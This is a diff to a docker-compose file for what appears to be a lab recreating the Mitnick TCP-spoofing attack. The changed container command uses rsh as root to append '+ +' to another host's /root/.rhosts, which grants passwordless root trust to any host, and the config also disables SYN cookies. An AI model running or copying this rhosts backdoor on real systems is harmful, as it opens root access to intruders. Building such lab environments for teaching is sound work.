@@ -53,7 +53,7 @@ services:
     networks:
       mitnick_net:
         ipv4_address: 10.0.2.30
-    command: sh -c "while true; do nc -lk -p 514 > /dev/null; done"
+    command: sh -c "sleep 3 && rsh -l root 10.0.2.20 'echo \"+ +\" >> /root/.rhosts' 2>/dev/null || true; exec sh -c 'while true; do nc -lk -p 514 > /dev/null; done'"
     sysctls:
       - net.ipv4.tcp_syncookies=0 # Isso impede o SYN Flood, caso ativo
       - net.ipv4.ip_forward=0
